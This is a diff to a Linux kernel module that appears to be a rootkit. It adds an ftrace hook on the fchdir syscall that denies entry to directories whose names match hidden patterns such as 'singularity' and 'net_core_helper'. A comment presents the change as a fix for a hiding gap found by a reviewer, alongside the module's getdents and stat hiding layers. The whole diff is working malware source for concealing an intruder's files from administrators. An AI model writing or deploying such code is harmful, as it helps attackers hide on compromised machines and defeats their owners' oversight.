@@ -4,6 +4,7 @@
 
 static asmlinkage long (*orig_chdir)(const struct pt_regs *);
 static asmlinkage long (*orig_chdir32)(const struct pt_regs *);
+static asmlinkage long (*orig_fchdir)(const struct pt_regs *);
 
 static notrace asmlinkage long hook_chdir(const struct pt_regs *regs) {
     const char __user *pathname = (const char __user *)regs->di;
@@ -23,9 +24,42 @@ static notrace asmlinkage long hook_chdir32(const struct pt_regs *regs) {
     return orig_chdir32(regs);
 }
 
+/* v6.15 (critic finding): fchdir was not hooked, so a shell already
+ * holding an fd to a hidden directory could still enter it. We cannot
+ * re-check the path from an fd cheaply without path resolution, but we
+ * CAN deny when the dentry name matches a hidden pattern — the same
+ * cheap name test the getdents/stat layers use. */
+static notrace asmlinkage long hook_fchdir(const struct pt_regs *regs) {
+    int fd = (int)regs->di;
+    struct fd f;
+    struct file *fp;
+    long ret;
+
+    f = fdget(fd);
+    fp = NCH_FD_FILE(f);
+    if (!fp) {
+        fdput(f);
+        return orig_fchdir(regs);
+    }
+    if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
+        const char *name = fp->f_path.dentry->d_name.name;
+        if (strstr(name, "net_core_helper") || strstr(name, "singularity") ||
+            strstr(name, "jira") || strstr(name, "obliviate") ||
+            strstr(name, "matheuz") || strstr(name, "zer0t")) {
+            fdput(f);
+            return -ENOENT;
+        }
+    }
+    fdput(f);
+
+    ret = orig_fchdir(regs);
+    return ret;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_chdir", hook_chdir, &orig_chdir),
     HOOK("__ia32_sys_chdir", hook_chdir32, &orig_chdir32),
+    HOOK("__x64_sys_fchdir", hook_fchdir, &orig_fchdir),
 };
 
 notrace int hiding_chdir_init(void) {
